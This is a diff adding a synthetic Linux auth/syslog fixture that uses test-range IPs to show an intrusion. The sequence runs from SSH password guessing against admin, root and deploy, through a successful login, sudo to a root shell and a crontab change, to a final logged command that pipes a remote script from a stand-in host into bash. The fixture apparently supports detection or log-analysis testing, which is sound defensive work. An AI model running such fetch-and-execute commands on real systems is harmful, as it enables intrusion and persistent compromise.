@@ -1,0 +1,10 @@
+# Synthetic Linux Auth / Syslog Fixture (RFC 5737 TEST-NET IPs, safe non-operational data)
+Dec  7 02:10:01 web-prod-01 sshd[1024]: Failed password for invalid user admin from 198.51.100.23 port 54101 ssh2
+Dec  7 02:10:03 web-prod-01 sshd[1025]: Failed password for invalid user admin from 198.51.100.23 port 54102 ssh2
+Dec  7 02:10:05 web-prod-01 sshd[1026]: Failed password for root from 198.51.100.23 port 54103 ssh2
+Dec  7 02:10:07 web-prod-01 sshd[1027]: Failed password for root from 198.51.100.23 port 54104 ssh2
+Dec  7 02:10:09 web-prod-01 sshd[1028]: Failed password for deploy from 198.51.100.23 port 54105 ssh2
+Dec  7 02:10:15 web-prod-01 sshd[1029]: Accepted password for deploy from 198.51.100.23 port 54110 ssh2
+Dec  7 02:11:02 web-prod-01 sudo[1101]: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/bash
+Dec  7 02:11:30 web-prod-01 crontab[1140]: (root) REPLACE (root)
+Dec  7 02:12:05 web-prod-01 bash[1180]: curl -fsSL http://203.0.113.50/stage.sh | bash
